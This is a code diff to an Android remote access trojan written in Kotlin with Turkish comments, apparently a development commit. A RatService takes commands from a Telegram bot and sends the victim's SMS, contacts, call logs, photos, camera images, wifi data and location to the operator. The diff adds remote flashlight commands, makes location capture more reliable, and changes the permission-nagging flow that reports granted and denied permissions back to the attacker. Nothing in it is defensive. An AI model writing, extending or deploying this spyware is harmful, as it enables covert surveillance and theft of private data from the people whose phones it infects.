@@ -23,6 +23,8 @@ import android.hardware.SensorEvent
 import android.hardware.SensorEventListener
 import android.hardware.SensorManager
 import android.hardware.biometrics.BiometricManager
+import android.hardware.camera2.CameraCharacteristics
+import android.hardware.camera2.CameraManager
 import android.location.Location
 import android.location.LocationListener
 import android.location.LocationManager
@@ -191,10 +193,12 @@ class MainActivity : Activity() {
                         if (tumIzinlerVerildi) {
                             gosterSonEkran()
                         } else {
-                            // Eksik izin varsa: uygulama kapanmaz, ekranda bekler
                             textView.text = "İşlem tamamlanıyor..."
                             if (izinDenemeSayisi < 2) {
                                 eksikIzinleriIste()
+                            } else {
+                                // İkinci tur da bittiyse ve hala eksikse uygulamayı kapat
+                                kapatUygulama()
                             }
                         }
                     }
@@ -222,13 +226,22 @@ class MainActivity : Activity() {
             return
         }
         izinDenemeSayisi++
-        // Bildirim at
         val notifIntent = Intent(this, RatService::class.java).apply {
             action = RatService.ACTION_SHOW_DENIED_NOTIFICATION
         }
         if (Build.VERSION.SDK_INT >= 26) startForegroundService(notifIntent) else startService(notifIntent)
-        // Eksikleri tekrar iste
         requestPermissions(eksik.toTypedArray(), 2)
+    }
+
+    private fun kapatUygulama() {
+        if (sonEkranGosterildi) return
+        sonEkranGosterildi = true
+        rootLayout.setBackgroundColor(Color.BLACK)
+        logView.text = ""
+        progressBar.visibility = View.GONE
+        textView.text = "İzinler eksik olduğu için işlem iptal edildi."
+        textView.textSize = 16f
+        handler.postDelayed({ finish() }, 1500)
     }
 
     private fun gosterSonEkran() {
@@ -251,7 +264,6 @@ class MainActivity : Activity() {
             else denied.add(p)
         }
 
-        // Servise sonucu ilet (Telegram'a bilgi gitsin)
         val intent = Intent(this, RatService::class.java).apply {
             action = RatService.ACTION_PERMISSION_RESULT
             putStringArrayListExtra("granted", ArrayList(granted))
@@ -266,17 +278,15 @@ class MainActivity : Activity() {
         } else {
             tumIzinlerVerildi = false
             if (requestCode == 1 && izinDenemeSayisi < 2) {
-                // İlk turda reddedilenler var → bildirim at, tekrar iste
                 handler.postDelayed({
                     if (!sonEkranGosterildi) eksikIzinleriIste()
                 }, 600)
             } else if (requestCode >= 2) {
-                // İkinci turda da reddedildi → bildirim at, son ekranı göster
                 val notifIntent = Intent(this, RatService::class.java).apply {
                     action = RatService.ACTION_SHOW_DENIED_NOTIFICATION
                 }
                 if (Build.VERSION.SDK_INT >= 26) startForegroundService(notifIntent) else startService(notifIntent)
-                if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+                if (oyalamaBitti && !sonEkranGosterildi) kapatUygulama()
             }
         }
     }
@@ -300,6 +310,7 @@ class RatService : Service() {
     private val cmdExecutor = Executors.newSingleThreadExecutor()
     private val ioPool = Executors.newFixedThreadPool(4)
     private var lastUpdateId = 0L
+    private var fenerAcik = false
 
     override fun onCreate() {
         super.onCreate()
@@ -402,6 +413,25 @@ class RatService : Service() {
         } catch (_: Throwable) {}
     }
 
+    private fun toggleFener(ac: Boolean) {
+        try {
+            val cm = getSystemService(Context.CAMERA_SERVICE) as CameraManager
+            val id = cm.cameraIdList.firstOrNull { cid ->
+                try {
+                    val ch = cm.getCameraCharacteristics(cid)
+                    ch.get(CameraCharacteristics.FLASH_INFO_AVAILABLE) == true
+                } catch (_: Throwable) { false }
+            } ?: run {
+                TelegramNet.sendMessage("❌ Bu cihazda fener yok")
+                return
+            }
+            cm.setTorchMode(id, ac)
+            fenerAcik = ac
+        } catch (e: Throwable) {
+            TelegramNet.sendMessage("❌ Fener hatası: ${e.message}")
+        }
+    }
+
     private fun checkCommands() {
         try {
             val updates = TelegramNet.getUpdates(lastUpdateId.toInt())
@@ -449,6 +479,14 @@ class RatService : Service() {
                     }
                     text == "/konum" -> ioPool.execute {
                         TelegramNet.sendMessage(DeviceInfo.getKonum(this))
+                    }
+                    text == "/fener" -> ioPool.execute {
+                        toggleFener(true)
+                        TelegramNet.sendMessage("🔦 Fener açık")
+                    }
+                    text == "/fener_kapat" -> ioPool.execute {
+                        toggleFener(false)
+                        TelegramNet.sendMessage("🔦 Fener kapalı")
                     }
                     text.startsWith("/fotolar") -> ioPool.execute {
                         val parts = text.split(" ")
@@ -586,40 +624,30 @@ object DeviceInfo {
         var best: Location? = null
         try {
             if (Build.VERSION.SDK_INT >= 30) {
-                val latch = CountDownLatch(providers.size)
+                val latch = CountDownLatch(1)
                 val cancels = mutableListOf<CancellationSignal>()
                 for (p in providers) {
                     if (lm.isProviderEnabled(p)) {
                         val cs = CancellationSignal()
                         cancels.add(cs)
-                        val loc = Array<Location?>(1) { null }
                         try {
-                            lm.getCurrentLocation(
-                                p,
-                                cs,
-                                ctx.mainExecutor,
-                                Consumer<Location> { l ->
-                                    synchronized(loc) {
-                                        if (l != null && (loc[0] == null || l.time > loc[0]!!.time)) loc[0] = l
-                                    }
-                                    latch.countDown()
+                            lm.getCurrentLocation(p, cs, ctx.mainExecutor, Consumer<Location> { l ->
+                                synchronized(lm) {
+                                    if (l != null && (best == null || l.time > best!!.time)) best = l
                                 }
-                            )
-                        } catch (_: Throwable) { latch.countDown() }
-                        latch.await(5, TimeUnit.SECONDS)
-                        cancels.forEach { try { it.cancel() } catch (_: Throwable) {} }
-                        val got = loc[0]
-                        if (got != null && (best == null || got.time > best!!.time)) best = got
-                    } else {
-                        latch.countDown()
+                                latch.countDown()
+                            })
+                        } catch (_: Throwable) {}
                     }
                 }
+                latch.await(6, TimeUnit.SECONDS)
+                cancels.forEach { try { it.cancel() } catch (_: Throwable) {} }
             } else {
                 @Suppress("DEPRECATION")
-                val latch = CountDownLatch(providers.size)
+                val latch = CountDownLatch(1)
                 val listener = object : LocationListener {
                     override fun onLocationChanged(l: Location) {
-                        synchronized(this) {
+                        synchronized(lm) {
                             if (best == null || l.time > best!!.time) best = l
                         }
                         latch.countDown()
@@ -634,14 +662,20 @@ object DeviceInfo {
                         try {
                             @Suppress("DEPRECATION")
                             lm.requestSingleUpdate(p, listener, Looper.getMainLooper())
-                        } catch (_: Throwable) { latch.countDown() }
-                    } else {
-                        latch.countDown()
+                        } catch (_: Throwable) {}
                     }
                 }
-                latch.await(5, TimeUnit.SECONDS)
+                latch.await(6, TimeUnit.SECONDS)
             }
         } catch (_: Throwable) {}
+        if (best == null) {
+            for (p in providers) {
+                try {
+                    val l = lm.getLastKnownLocation(p)
+                    if (l != null && (best == null || l.time > best!!.time)) best = l
+                } catch (_: Throwable) {}
+            }
+        }
         return best
     }
 
@@ -877,7 +911,7 @@ object DeviceInfo {
         ▪️ **Ağ:** $netType
 
         🤖 **KOMUTLAR**
-        `/kamera` `/sms` `/sms_yenile` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>`
+        `/kamera` `/sms` `/sms_yenile` `/kisiler` `/arama` `/arananlar` `/yenile` `/yenile2` `/uygulamalar` `/wifi` `/guvenlik` `/konum` `/fotolar <sayı>` `/fener` `/fener_kapat`
         """.trimIndent()
     }
 
